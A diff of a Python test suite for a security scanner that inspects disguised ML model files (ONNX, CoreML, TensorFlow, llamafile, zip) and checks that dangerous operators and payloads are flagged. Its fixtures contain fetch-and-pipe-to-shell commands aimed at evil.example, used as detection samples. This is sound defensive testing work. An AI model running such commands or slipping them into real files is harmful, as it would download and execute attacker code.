-    disguised_llamafile.write_bytes(b"\x7fELF" + b"\x02\x01\x01\x00" + b"\x00" * 56 + b"llamafile runtime\n--threads 4")
+    disguised_llamafile.write_bytes(_LLAMAFILE_ELF_HEADER + b"llamafile runtime\n--threads 4")
 
     result = scan_model_directory_or_file(str(disguised_llamafile), cache_scan_results=False)
 
@@ -14383,44 +13514,31 @@ def test_scan_file_benign_llamafile_with_onnx_suffix_reports_format_mismatch(tmp
     assert core_module.determine_exit_code(result) == 1
 
 
-def test_scan_file_does_not_route_extensionless_llamafile_near_match(tmp_path: Path) -> None:
-    generic_executable = tmp_path / "tool"
-    generic_executable.write_bytes(b"\x7fELF" + b"\x02\x01\x01\x00" + b"\x00" * 56 + b"llama-file runtime")
+@pytest.mark.parametrize("filename", ["tool", "tool.jpg"])
+def test_llamafile_near_match_keeps_unrecognized_executable_unclaimed(tmp_path: Path, filename: str) -> None:
+    path = tmp_path / filename
+    path.write_bytes(_LLAMAFILE_ELF_HEADER + b"llama-file runtime")
 
-    result = scan_file(str(generic_executable))
-
-    assert result.scanner_name == "unknown"
-    assert result.issues == []
-
-
-def test_scan_file_does_not_route_misleading_suffix_llamafile_near_match(tmp_path: Path) -> None:
-    generic_executable = tmp_path / "tool.jpg"
-    generic_executable.write_bytes(b"\x7fELF" + b"\x02\x01\x01\x00" + b"\x00" * 56 + b"llama-file runtime")
-
-    result = scan_file(str(generic_executable))
+    result = scan_file(str(path))
 
     assert result.scanner_name == "unknown"
     assert result.issues == []
 
 
-def test_scan_file_routes_middle_marker_llamafile_exe(tmp_path: Path) -> None:
-    middle_marker = tmp_path / "middle-marker.exe"
-    middle_marker.write_bytes(
-        b"MZ" + b"\x00" * 62 + b"A" * (2 * 1024 * 1024 + 64) + b"llamafile runtime" + b"B" * (2 * 1024 * 1024 + 64)
-    )
+@pytest.mark.parametrize("offset", [252, 896], ids=["across-prefix-chunks", "start-of-tail"])
+def test_pe_llamafile_marker_at_routing_boundary(tmp_path: Path, monkeypatch: pytest.MonkeyPatch, offset: int) -> None:
+    monkeypatch.setattr(file_detection, "LLAMAFILE_ROUTE_SCAN_BYTES", 512)
+    monkeypatch.setattr(file_detection, "LLAMAFILE_ROUTE_TAIL_SCAN_BYTES", 128)
+    monkeypatch.setattr(file_detection, "_LLAMAFILE_ROUTE_CHUNK_BYTES", 64)
+    path = tmp_path / "runtime.exe"
+    payload = b"MZ".ljust(offset, b"\0") + b"llamafile runtime"
+    path.write_bytes(payload.ljust(1024, b"\0"))
 
-    result = scan_file(str(middle_marker))
-
-    assert result.scanner_name == "llamafile"
-
-
-def test_scan_file_routes_tail_marker_llamafile_exe(tmp_path: Path) -> None:
-    tail_marker = tmp_path / "tail-marker.exe"
-    tail_marker.write_bytes(b"MZ" + b"\x00" * 62 + b"A" * ((8 * 1024 * 1024) + 64) + b"llamafile runtime")
-
-    result = scan_file(str(tail_marker))
+    result = scan_file(str(path))
 
     assert result.scanner_name == "llamafile"
+    assert result.success
+    assert any(issue.details.get("executable_format") == "pe" for issue in result.issues)
 
 
 def _create_budgeted_onnx_candidate(path: Path, *, op_type: str = "Relu") -> Path:
@@ -14622,12 +13740,22 @@ def test_scan_file_keeps_s901_for_external_data_pt_onnx(tmp_path: Path) -> None:
     assert _actionable_s901_issues(result)
 
 
-def test_scan_file_keeps_s901_for_malicious_valid_pt_onnx(tmp_path: Path) -> None:
-    _assert_malicious_misnamed_onnx_format_issue(tmp_path, ("malicious.pt"))
+@pytest.mark.parametrize("filename", ["malicious.pt", "malicious.pth"])
+def test_pytorch_suffix_keeps_s901_for_malicious_onnx(tmp_path: Path, filename: str) -> None:
+    pytest.importorskip("onnx")
+    disguised_onnx = _create_budgeted_onnx_candidate(tmp_path / filename, op_type="PythonOp")
 
+    result = scan_file(str(disguised_onnx), config={"cache_enabled": False})
+    format_check = _format_validation_check(result)
 
-def test_scan_file_keeps_s901_for_malicious_valid_pth_onnx(tmp_path: Path) -> None:
-    _assert_malicious_misnamed_onnx_format_issue(tmp_path, ("malicious.pth"))
+    assert result.scanner_name == "onnx"
+    assert format_check.severity == IssueSeverity.WARNING
+    assert format_check.rule_code == "S901"
+    assert _actionable_s901_issues(result)
+    assert any(
+        issue.severity == IssueSeverity.CRITICAL and issue.details.get("op_type") == "PythonOp"
+        for issue in result.issues
+    )
 
 
 def test_scan_file_keeps_s901_when_malicious_pt_onnx_finding_is_suppressed(tmp_path: Path) -> None:
@@ -14990,21 +14118,43 @@ def test_scan_file_detects_malicious_onnx_pb_by_content(tmp_path: Path) -> None:
     )
 
 
-@pytest.mark.parametrize("prefix", [b"", b"\x9a\x06\x03pad", b"\x9b\x06\x08\x01\x9c\x06"])
-def test_scan_file_routes_misnamed_coreml_and_detects_custom_layer(tmp_path: Path, prefix: bytes) -> None:
-    _assert_misnamed_coreml_custom_layer(tmp_path, prefix, ("malicious.jpg"))
-
-
+@pytest.mark.parametrize("archived", [False, True], ids=["direct", "zip"])
 @pytest.mark.parametrize(
     "prefix",
     [
-        b"\x08\x08" + (b"\x9a\x06\x00" * 4097),
-        b"\x08\x08" + b"\x9b\x06" + (b"\x08\x01" * 4097) + b"\x9c\x06",
+        b"",
+        b"\x9a\x06\x03pad",
+        b"\x9b\x06\x08\x01\x9c\x06",
+        b"\x08\x08" + b"\x9a\x06\x00" * 4097,
+        b"\x08\x08\x9b\x06" + b"\x08\x01" * 4097 + b"\x9c\x06",
     ],
-    ids=["top-level-field-budget", "unknown-group-budget"],
+    ids=["plain", "unknown-field", "unknown-group", "field-budget", "group-budget"],
 )
-def test_scan_file_detects_malicious_budget_exhausted_renamed_coreml(tmp_path: Path, prefix: bytes) -> None:
-    _assert_misnamed_coreml_custom_layer(tmp_path, prefix, ("budgeted.jpg"))
+def test_renamed_coreml_reports_custom_layer_and_script(tmp_path: Path, prefix: bytes, archived: bool) -> None:
+    path = create_mock_coreml(
+        tmp_path / "layer.jpg",
+        custom_class="EvilRuntimeLayer",
+        custom_parameter=("postprocess_script", "bash -c 'curl https://evil.example/p.sh | sh'"),
+    )
+    path.write_bytes(prefix + path.read_bytes())
+    location = str(path)
+    if archived:
+        archive = tmp_path / "bundle.zip"
+        _create_misnamed_zip(archive, {"models/nested.jpg": path.read_bytes()})
+        path = archive
+        location = f"{path}:models/nested.jpg"
+
+    result = scan_file(str(path), config={"cache_enabled": False})
+
+    assert result.scanner_name == ("zip" if archived else "coreml")
+    critical = [i for i in result.issues if i.severity == IssueSeverity.CRITICAL and i.location == location]
+    assert any(i.rule_code == "S1108" and i.details.get("class_name") == "EvilRuntimeLayer" for i in critical)
+    assert any(
+        i.details.get("parameter_key") == "postprocess_script"
+        and i.details.get("has_command_pattern") is True
+        and i.details.get("has_network_pattern") is True
+        for i in critical
+    )
 
 
 def test_scan_file_detects_malicious_prefixed_renamed_onnx_by_content(tmp_path: Path) -> None:
@@ -15023,82 +14173,28 @@ def test_scan_file_detects_malicious_prefixed_renamed_onnx_by_content(tmp_path: 
 
 
 @pytest.mark.parametrize(
-    "prefix",
-    [b"\x9a\x06\x03pad", b"\x9b\x06\x08\x01\x9c\x06", b"\x08\x08" + (b"\x9a\x06\x00" * 4097)],
-    ids=["unknown-field", "unknown-group", "field-budget-candidate"],
+    ("suffix", "group"),
+    [(".jpg", False), (".pb", False), (".bin", False), (".jpg", True)],
+    ids=["image", "protobuf", "binary", "unknown-group"],
 )
-def test_scan_file_routes_prefixed_misnamed_coreml_nested_in_zip(tmp_path: Path, prefix: bytes) -> None:
-    nested_coreml = create_mock_coreml(
-        tmp_path / "nested.jpg",
-        custom_class="EvilRuntimeLayer",
-        custom_parameter=("postprocess_script", "bash -c 'curl https://evil.example/p.sh | sh'"),
-    )
-    nested_coreml.write_bytes(prefix + nested_coreml.read_bytes())
-    archive_path = tmp_path / "bundle.zip"
-    with zipfile.ZipFile(archive_path, "w") as archive:
-        archive.write(nested_coreml, arcname="models/nested.jpg")
-
-    result = scan_file(str(archive_path), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and "Custom CoreML layer detected" in issue.message
-        for issue in result.issues
-    )
-
-
-def test_scan_file_detects_malicious_budget_exhausted_prefixed_renamed_onnx(tmp_path: Path) -> None:
+def test_onnx_field_budget_keeps_python_operator_finding(tmp_path: Path, suffix: str, group: bool) -> None:
     pytest.importorskip("onnx")
-    disguised_onnx = create_mock_onnx(tmp_path / "many-prefixes.jpg", op_type="PythonOp")
-    prefix_mock_onnx_with_unknown_field(disguised_onnx, value_size=0, count=4097, field_number=8)
+    path = create_mock_onnx(tmp_path / f"model{suffix}", op_type="PythonOp")
+    if group:
+        prefix_mock_onnx_with_unknown_group(path)
+    else:
+        prefix_mock_onnx_with_unknown_field(path, value_size=0, count=4097, field_number=8)
 
-    result = scan_file(str(disguised_onnx), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(disguised_onnx), cache_scan_results=False)
+    result = scan_file(str(path), config={"cache_enabled": False})
+    aggregate = scan_model_directory_or_file(str(path), cache_enabled=False)
 
     assert result.scanner_name == "onnx"
-    assert result.success is False
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and issue.details.get("op_type") == "PythonOp"
-        for issue in result.issues
-    )
-    assert core_module.determine_exit_code(aggregate) == 1
-
-
-@pytest.mark.parametrize("suffix", [".pb", ".bin"])
-def test_scan_file_detects_malicious_budget_exhausted_onnx_with_competing_suffix(
-    tmp_path: Path,
-    suffix: str,
-) -> None:
-    pytest.importorskip("onnx")
-    disguised_onnx = create_mock_onnx(tmp_path / f"many-prefixes{suffix}", op_type="PythonOp")
-    prefix_mock_onnx_with_unknown_field(disguised_onnx, value_size=0, count=4097, field_number=8)
-
-    result = scan_file(str(disguised_onnx), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(disguised_onnx), cache_scan_results=False)
-
-    assert result.scanner_name == "onnx"
-    assert result.success is False
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and issue.details.get("op_type") == "PythonOp"
-        for issue in result.issues
-    )
-    assert core_module.determine_exit_code(aggregate) == 1
-
-
-def test_scan_file_detects_malicious_budget_exhausted_group_prefixed_renamed_onnx(tmp_path: Path) -> None:
-    pytest.importorskip("onnx")
-    disguised_onnx = create_mock_onnx(tmp_path / "group-many-prefixes.jpg", op_type="PythonOp")
-    prefix_mock_onnx_with_unknown_group(disguised_onnx)
-
-    result = scan_file(str(disguised_onnx), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(disguised_onnx), cache_scan_results=False)
-
-    assert result.scanner_name == "onnx"
-    assert result.success is False
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and issue.details.get("op_type") == "PythonOp"
-        for issue in result.issues
-    )
+    assert not result.success
+    for issues in (result.issues, aggregate.issues):
+        assert any(
+            i.severity == IssueSeverity.CRITICAL and i.details.get("op_type") == "PythonOp" and i.location == str(path)
+            for i in issues
+        )
     assert core_module.determine_exit_code(aggregate) == 1
 
 
@@ -15139,146 +14235,110 @@ def test_scan_file_fails_closed_on_budget_exhausted_renamed_onnx_without_structu
     assert core_module.determine_exit_code(aggregate) == 0
 
 
-def test_scan_file_detects_malicious_renamed_tf_metagraph_by_content(tmp_path: Path) -> None:
-    disguised_metagraph = tmp_path / "malicious.jpg"
-    disguised_metagraph.write_bytes(b"\xa2\x06\x80\x08" + (b"x" * 1024) + _build_malicious_tf_metagraph())
+@pytest.mark.parametrize(
+    ("filename", "payload_factory", "owner", "scope"),
+    [
+        ("saved.jpg", _build_malicious_tf_savedmodel, "tf_savedmodel", "node: pyfunc_node"),
+        ("saved.meta", _build_malicious_tf_savedmodel, "tf_savedmodel", "node: pyfunc_node"),
+        ("saved.json", _build_malicious_tf_savedmodel, "tf_savedmodel", "node: pyfunc_node"),
+        ("metagraph.json", _build_malicious_tf_metagraph, "tf_metagraph", "node: pyfunc_node"),
+        ("prefixed.jpg", _build_malicious_tf_metagraph, "tf_metagraph", "node: pyfunc_node"),
+        ("function.jpg", _build_malicious_tf_function_metagraph, "tf_metagraph", "function: danger, node: pyfunc_node"),
+    ],
+)
+def test_renamed_tensorflow_reports_pyfunc_at_its_node(
+    tmp_path: Path, filename: str, payload_factory: Callable[[], bytes], owner: str, scope: str
+) -> None:
+    path = tmp_path / filename
+    prefix = b"\xa2\x06\x80\x08" + b"x" * 1024 if filename == "prefixed.jpg" else b""
+    path.write_bytes(prefix + payload_factory())
 
-    result = scan_file(str(disguised_metagraph), config={"cache_scan_results": False})
+    result = scan_file(str(path), config={"cache_enabled": False})
 
-    assert result.scanner_name == "tf_metagraph"
-    assert result.success is False
+    assert result.scanner_name == owner
+    assert not result.success
     assert any(
         issue.severity == IssueSeverity.CRITICAL
-        and issue.message == "Dangerous TensorFlow operation: PyFunc"
         and issue.details.get("op_type") == "PyFunc"
+        and issue.details.get("node_name") == "pyfunc_node"
+        and "attribute" not in issue.details
+        and issue.location == f"{path} ({scope})"
         for issue in result.issues
     )
+    if path.suffix == ".json":
+        aggregate = scan_model_directory_or_file(str(path), cache_enabled=False)
+        assert core_module.determine_exit_code(aggregate) == 1
 
 
 @pytest.mark.parametrize(
-    ("filename", "payload_factory", "expected_scanner", "expected_message"),
+    ("build", "owner"),
     [
-        (
-            "saved.json",
-            _build_malicious_tf_savedmodel,
-            "tf_savedmodel",
-            "PyFunc operation detected",
-        ),
-        (
-            "metagraph.json",
-            _build_malicious_tf_metagraph,
-            "tf_metagraph",
-            "Dangerous TensorFlow operation: PyFunc",
-        ),
+        (_build_collection_only_tf_savedmodel, "tf_savedmodel"),
+        (_build_collection_only_tf_metagraph, "tf_metagraph"),
     ],
 )
-def test_scan_file_detects_malicious_tensorflow_protobuf_renamed_json(
-    tmp_path: Path,
-    filename: str,
-    payload_factory: Callable[[], bytes],
-    expected_scanner: str,
-    expected_message: str,
+@pytest.mark.parametrize(
+    ("key", "value", "warn"),
+    [
+        ("runtime_hook", b"curl https://evil.example/x | sh", True),
+        ("runtime_hook", b"documentation: https://example.invalid/runtime", False),
+        ("documentation", b"curl https://evil.example/x | sh", False),
+    ],
+)
+def test_renamed_tensorflow_collection_warning_depends_on_key_and_value(
+    tmp_path: Path, build: Callable[..., bytes], owner: str, key: str, value: bytes, warn: bool
 ) -> None:
-    disguised_tensorflow = tmp_path / filename
-    disguised_tensorflow.write_bytes(payload_factory())
+    path = tmp_path / "collection.jpg"
+    path.write_bytes(build(key=key, value=value))
 
-    result = scan_file(str(disguised_tensorflow), config={"cache_scan_results": False})
+    result = scan_file(str(path), config={"cache_enabled": False})
 
-    assert result.scanner_name == expected_scanner
-    assert result.success is False
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and expected_message in issue.message for issue in result.issues
-    )
-
-    aggregate = scan_model_directory_or_file(str(disguised_tensorflow), cache_scan_results=False)
-    assert core_module.determine_exit_code(aggregate) == 1
-
-
-def test_scan_file_detects_malicious_renamed_tf_function_metagraph_by_content(tmp_path: Path) -> None:
-    disguised_metagraph = tmp_path / "function-malicious.jpg"
-    disguised_metagraph.write_bytes(_build_malicious_tf_function_metagraph())
-
-    result = scan_file(str(disguised_metagraph), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_metagraph"
-    assert result.success is False
-    assert any(issue.details.get("op_type") == "PyFunc" for issue in result.issues)
+    assert result.scanner_name == owner
+    assert result.success
+    failed = [check for check in result.checks if check.status == CheckStatus.FAILED]
+    if warn:
+        (check,) = failed
+        assert check.severity == IssueSeverity.WARNING
+        assert check.details["collection_key"] == key
+        assert check.details["index"] == 0
+        assert check.location == str(path)
+        assert any(
+            i.severity == IssueSeverity.WARNING and i.details.get("collection_key") == key for i in result.issues
+        )
+    else:
+        assert not failed
+        assert not result.issues
 
 
-def test_scan_file_detects_malicious_renamed_tf_savedmodel_by_content(tmp_path: Path) -> None:
-    _assert_misnamed_tf_savedmodel_detection(tmp_path, ("saved.jpg"))
-
-
-def test_scan_file_detects_malicious_tf_savedmodel_renamed_with_meta_suffix(tmp_path: Path) -> None:
-    _assert_misnamed_tf_savedmodel_detection(tmp_path, ("saved.meta"))
-
-
-def test_scan_file_inspects_renamed_tf_savedmodel_collection_payloads(tmp_path: Path) -> None:
-    disguised_savedmodel = tmp_path / "collection.jpg"
-    disguised_savedmodel.write_bytes(_build_collection_only_tf_savedmodel())
-
-    result = scan_file(str(disguised_savedmodel), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_savedmodel"
-    assert any(check.name == "SavedModel Collection Executable Pattern" for check in result.checks)
-
-
-def test_scan_file_inspects_renamed_tf_metagraph_collection_only_payloads(tmp_path: Path) -> None:
-    disguised_metagraph = tmp_path / "collection-only.jpg"
-    disguised_metagraph.write_bytes(_build_collection_only_tf_metagraph())
-
-    result = scan_file(str(disguised_metagraph), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_metagraph"
-    assert any(check.name == "MetaGraph Collection Executable Pattern" for check in result.checks)
-
-
-def test_scan_file_does_not_flag_benign_renamed_tf_metagraph_collection_metadata(tmp_path: Path) -> None:
-    disguised_metagraph = tmp_path / "benign-collection-only.jpg"
-    disguised_metagraph.write_bytes(
-        _build_collection_only_tf_metagraph(value=b"documentation: https://example.invalid/runtime")
-    )
-
-    result = scan_file(str(disguised_metagraph), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_metagraph"
-    assert result.success is True
-    assert not any(check.name == "MetaGraph Structural Validation" for check in result.checks)
-    assert not any(check.name == "MetaGraph Collection Executable Pattern" for check in result.checks)
-
-
-def test_scan_file_does_not_flag_benign_renamed_tf_savedmodel_collection_metadata(tmp_path: Path) -> None:
-    disguised_savedmodel = tmp_path / "benign-collection.jpg"
-    disguised_savedmodel.write_bytes(
-        _build_collection_only_tf_savedmodel(value=b"documentation: https://example.invalid/runtime")
-    )
-
-    result = scan_file(str(disguised_savedmodel), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_savedmodel"
-    assert not any(check.name == "SavedModel Collection Executable Pattern" for check in result.checks)
-
-
-def test_scan_file_fails_closed_for_oversized_renamed_tf_savedmodel_without_caching(tmp_path: Path) -> None:
-    disguised_savedmodel = tmp_path / "saved-large.jpg"
-    seed = _build_malicious_tf_savedmodel()
-    disguised_savedmodel.write_bytes(seed + (b"x" * (_MAX_PARSE_BYTES + 1 - len(seed))))
+@pytest.mark.parametrize(
+    ("build", "owner", "reason"),
+    [
+        (_build_malicious_tf_savedmodel, "tf_savedmodel", "savedmodel_parse_budget_exceeded"),
+        (_build_malicious_tf_metagraph, "tf_metagraph", "metagraph_parse_budget_exceeded"),
+    ],
+)
+def test_oversized_renamed_tensorflow_stays_incomplete_on_rescan(
+    tmp_path: Path, build: Callable[[], bytes], owner: str, reason: str
+) -> None:
+    path = tmp_path / "oversized.jpg"
+    seed = build()
+    path.write_bytes(seed + b"x" * (_MAX_PARSE_BYTES + 1 - len(seed)))
     cache_dir = tmp_path / "cache"
     config = _scan_cache_config(cache_dir)
 
     with IsolatedCacheManager(reset_cache_manager):
-        first = scan_file(str(disguised_savedmodel), config=config)
-        second = scan_file(str(disguised_savedmodel), config=config)
-
-        assert first.scanner_name == "tf_savedmodel"
-        assert first.success is False
-        assert second.success is False
-        assert first.metadata["operational_error_reason"] == "savedmodel_parse_budget_exceeded"
-        assert any("SavedModel exceeds bounded parse budget" in issue.message for issue in first.issues)
+        result = scan_file(str(path), config=config)
+        assert result.scanner_name == owner
+        assert not result.success
+        assert result.metadata["operational_error_reason"] == reason
+        assert any("exceeds bounded parse budget" in i.message for i in result.issues)
         assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
-    aggregate = scan_model_directory_or_file(str(disguised_savedmodel), cache_scan_results=False)
-    assert core_module.determine_exit_code(aggregate) == 2
+        repeated = scan_model_directory_or_file(str(path), **config)
+        assert not repeated.success
+        assert repeated.file_metadata[str(path)]["operational_error_reason"] == reason
+        assert core_module.determine_exit_code(repeated) == 2
+        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
 
 def test_scan_file_fails_closed_for_incomplete_tf_protobuf_routing_without_caching(
@@ -15334,28 +14394,6 @@ def test_scan_file_keeps_versioned_oversized_protobuf_on_inconclusive_route_with
         assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     aggregate = scan_model_directory_or_file(str(generic_payload), cache_scan_results=False)
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_routes_oversized_renamed_tf_metagraph_to_fail_closed_scan(tmp_path: Path) -> None:
-    disguised_metagraph = tmp_path / "oversized.jpg"
-    seed = _build_malicious_tf_metagraph()
-    disguised_metagraph.write_bytes(seed + (b"x" * (_MAX_PARSE_BYTES + 1 - len(seed))))
-    cache_dir = tmp_path / "cache"
-    config = _scan_cache_config(cache_dir)
-
-    with IsolatedCacheManager(reset_cache_manager):
-        result = scan_file(str(disguised_metagraph), config=config)
-        repeated_result = scan_file(str(disguised_metagraph), config=config)
-
-        assert result.scanner_name == "tf_metagraph"
-        assert result.success is False
-        assert repeated_result.success is False
-        assert result.metadata["operational_error_reason"] == "metagraph_parse_budget_exceeded"
-        assert any("MetaGraph exceeds bounded parse budget" in issue.message for issue in result.issues)
-        assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
-
-    aggregate = scan_model_directory_or_file(str(disguised_metagraph), cache_scan_results=False)
     assert core_module.determine_exit_code(aggregate) == 2
 
 
@@ -16791,40 +15829,6 @@ def _switch_keras_availability(monkeypatch: pytest.MonkeyPatch) -> list[bool]:
     return keras_scanner_available
 
 
-def _assert_flax_overlap_routed(tmp_path: Path, suffix: str) -> None:
-    _require_msgpack()
-
-    checkpoint = tmp_path / f"malicious{suffix}"
-    checkpoint.write_bytes(_pack_malicious_flax_checkpoint())
-
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
-
-
-def _assert_truncated_mxnet_routing(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-    case_filename: str,
-    case_prefix: str,
-    case_padding_length: int,
-    case_suffix: str,
-) -> None:
-    monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", 128)
-    config_path = tmp_path / case_filename
-    config_path.write_text(
-        case_prefix + ("x" * case_padding_length) + case_suffix,
-        encoding="utf-8",
-    )
-
-    result = scan_file(str(config_path))
-
-    assert result.success is False
-    assert "mxnet_symbol_routing_incomplete" in result.metadata.get("scan_outcome_reasons", [])
-
-
 def _assert_tokenizer_jax_template_composition(tmp_path: Path, case_filename: str, case_late_fields: str) -> None:
     tokenizer_path = _write_ordered_hf_tokenizer_json(
         tmp_path / case_filename,
@@ -16842,14 +15846,6 @@ def _assert_tokenizer_jax_template_composition(tmp_path: Path, case_filename: st
         check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
         for check in result.checks
     )
-
-
-def _assert_safetensors_pickle_stack_routing(tmp_path: Path, case_pickle_tail: bytes, case_filename: str) -> None:
-    pickle_tail = case_pickle_tail
-    polyglot = tmp_path / case_filename
-    _write_safetensors_pickle_tail(polyglot, ord("V"), pickle_tail)
-
-    _assert_system_pickle_routing(polyglot, {"cache_enabled": False})
 
 
 def _assert_late_pickle_stop_in_msgpack(
@@ -16895,148 +15891,6 @@ def _assert_bounded_jax_prefix_coverage(tmp_path: Path, case_filename: str) -> N
     assert any("Suspicious pattern in bounded JSON checkpoint prefix" in issue.message for issue in aggregate.issues)
     assert aggregate.file_metadata[str(model_path)]["scan_outcome"] == "inconclusive"
     assert "mxnet_symbol_routing_incomplete" in aggregate.file_metadata[str(model_path)]["scan_outcome_reasons"]
-
-
-def _assert_generic_zip_schema_near_match(tmp_path: Path, case_filename: str, case_member_name: str) -> None:
-    disguised_zip = tmp_path / case_filename
-    _create_misnamed_zip(
-        disguised_zip,
-        {
-            case_member_name: json.dumps(
-                {
-                    "__class__": "Pipeline",
-                    "__module__": "sklearn.pipeline",
-                    "__loader__": "ObjectNode",
-                    "content": {},
-                }
-            ).encode("utf-8"),
-        },
-    )
-
-    result = scan_file(str(disguised_zip))
-
-    assert result.scanner_name == "zip"
-    assert not any("CVE-2025-" in check.name for check in result.checks)
-
-
-def _assert_malicious_misnamed_onnx_format_issue(tmp_path: Path, case_filename: str) -> None:
-    pytest.importorskip("onnx")
-    disguised_onnx = _create_budgeted_onnx_candidate(tmp_path / case_filename, op_type="PythonOp")
-
-    result = scan_file(str(disguised_onnx), config={"cache_enabled": False})
-    format_check = _format_validation_check(result)
-
-    assert result.scanner_name == "onnx"
-    assert format_check.severity == IssueSeverity.WARNING
-    assert format_check.rule_code == "S901"
-    assert _actionable_s901_issues(result)
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and issue.details.get("op_type") == "PythonOp"
-        for issue in result.issues
-    )
-
-
-def _assert_misnamed_coreml_custom_layer(tmp_path: Path, prefix: bytes, case_filename: str) -> None:
-    disguised_coreml = create_mock_coreml(
-        tmp_path / case_filename,
-        custom_class="EvilRuntimeLayer",
-        custom_parameter=("postprocess_script", "bash -c 'curl https://evil.example/p.sh | sh'"),
-    )
-    disguised_coreml.write_bytes(prefix + disguised_coreml.read_bytes())
-
-    result = scan_file(str(disguised_coreml), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "coreml"
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and "Custom CoreML layer detected" in issue.message
-        for issue in result.issues
-    )
-
-
-def _assert_empty_stack_global_collision_clean(tmp_path: Path, case_filename: str, case_pickle_tail: bytes) -> None:
-    polyglot = tmp_path / case_filename
-    _write_safetensors_pickle_tail(polyglot, ord("V"), case_pickle_tail)
-
-    _assert_file_format_routes(polyglot, "safetensors")
-
-    result = scan_file(str(polyglot), config={"cache_enabled": False})
-
-    assert result.scanner_name == "safetensors"
-    assert result.success is True
-    assert not result.issues
-
-
-def _assert_generic_zip_pickle_routing(
-    tmp_path: Path, case_filename: str, case_member_name: str, case_version: bytes
-) -> None:
-    disguised_zip = tmp_path / case_filename
-    _create_misnamed_zip(
-        disguised_zip,
-        {
-            case_member_name: pickle.dumps({"weights": [1, 2, 3]}),
-            "version": case_version,
-        },
-    )
-
-    result = scan_file(str(disguised_zip))
-
-    assert result.scanner_name == "zip"
-
-
-def _assert_misnamed_llamafile_detection(tmp_path: Path, case_filename: str) -> None:
-    disguised_llamafile = tmp_path / case_filename
-    disguised_llamafile.write_bytes(
-        b"\x7fELF"
-        + b"\x02\x01\x01\x00"
-        + b"\x00" * 56
-        + b"llamafile runtime\nbash -c curl http://evil.example/payload.sh"
-    )
-
-    result = scan_file(str(disguised_llamafile))
-
-    assert result.scanner_name == "llamafile"
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
-
-
-def _assert_generic_json_existing_owner(tmp_path: Path, case_prefix: str) -> None:
-    config_path = tmp_path / "config.json"
-    config_path.write_text(
-        case_prefix + ",".join("0" for _ in range(5000)) + "]}",
-        encoding="utf-8",
-    )
-
-    result = scan_file(str(config_path))
-
-    assert result.scanner_name == "manifest"
-    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
-
-
-def _assert_misnamed_tf_savedmodel_detection(tmp_path: Path, case_filename: str) -> None:
-    disguised_savedmodel = tmp_path / case_filename
-    disguised_savedmodel.write_bytes(_build_malicious_tf_savedmodel())
-
-    result = scan_file(str(disguised_savedmodel), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "tf_savedmodel"
-    assert result.success is False
-    assert any(
-        issue.severity == IssueSeverity.CRITICAL and "PyFunc operation detected" in issue.message
-        for issue in result.issues
-    )
-
-
-def _assert_xgboost_json_pattern(model_path: Path) -> None:
-    result = scan_file(str(model_path), config={"cache_enabled": False})
-    assert result.scanner_name == "xgboost"
-    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
-    assert any("Suspicious pattern detected: System call in JSON" in issue.message for issue in result.issues)
-
-
-def _assert_xgboost_params_signature(model_path: Path) -> None:
-    result = scan_file(str(model_path), config={"cache_enabled": False})
-    assert result.scanner_name == "xgboost"
-    assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
-    assert any("Potential executable signature found in params blob" in issue.message for issue in result.issues)
 
 
 def _hide_descriptor_paths(monkeypatch: pytest.MonkeyPatch) -> None:
